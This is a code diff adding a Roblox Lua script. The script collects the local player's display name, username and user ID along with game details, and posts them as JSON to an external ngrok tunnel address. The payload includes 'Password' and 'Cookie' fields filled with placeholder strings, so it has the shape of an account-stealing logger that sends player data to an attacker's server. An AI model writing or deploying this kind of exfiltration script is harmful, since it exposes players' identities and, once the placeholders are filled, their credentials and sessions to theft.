@@ -1,0 +1,44 @@
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
+
+local Player = game.Players.LocalPlayer
+
+local DisplayName = Player.DisplayName
+local UserName = Player.Name
+local UserId = Player.UserId
+
+local Server_url = "https://undazed-kaylynn-paradoxical.ngrok-free.dev/Send"
+
+local placeId = game.PlaceId
+local placeName = MarketplaceService:GetProductInfo(placeId).Name
+local placeVersion = game.PlaceVersion
+local jobId = game.JobId
+
+local Data = {
+	DisplayName = DisplayName,
+	UserName = UserName,
+	UserId = UserId,
+	Password = "NotRealPasswordLolGuys",
+	Cookie = "NotRealCookieLolGuys",
+	GameName = placeName,
+	GameID = tostring(placeId),
+	GameVersion = tostring(placeVersion),
+	JobID = tostring(jobId)
+}
+
+local JSONData = HttpService:JSONEncode(Data)
+
+local success, response = pcall(function()
+	return HttpService:PostAsync(
+		Server_url,
+		JSONData,
+		Enum.HttpContentType.ApplicationJson
+	)
+end)
+
+if success then
+	print("Response:", response)
+else
+	warn("HTTP failed:", response)
+end
+
